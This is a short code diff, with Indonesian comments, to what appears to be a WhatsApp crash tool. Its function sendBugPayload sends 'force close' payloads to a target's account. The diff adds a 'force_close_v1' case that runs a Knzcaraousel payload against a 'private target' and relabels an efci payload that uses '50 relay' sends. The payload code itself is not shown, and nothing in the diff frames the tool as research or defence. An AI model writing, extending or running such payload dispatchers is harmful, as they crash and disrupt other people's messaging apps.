@@ -4,6 +4,7 @@ const { sleep } = require('../utils/helper'); // dipakai lagi saat payload arsip
 // AKTIF: hanya force_close. Semua payload lain diarsipkan di bawah dan
 // tidak bisa dipanggil lewat API sampai komentarnya dibuka kembali.
 const SUPPORTED_PAYLOADS = [
+  'force_close_v1',
   'force_close',
   'dellay',
 
@@ -39,8 +40,12 @@ async function sendBugPayload(sock, bug, targetJid) {
   };
 
   switch (bug) {
+    case "force_close_v1":
+      // Payload FORCE CLOSE V1 menjalankan Knzcaraousel (target pribadi).
+      await runOnce(() => bugs.Knzcaraousel(sock, targetJid));
+      break;
     case "force_close":
-      // Payload force close menjalankan efci (50 relay).
+      // Payload FORCE CLOSE V2 menjalankan efci (50 relay).
       await runOnce(() => bugs.efci(sock, targetJid));
       break;
     case "dellay":
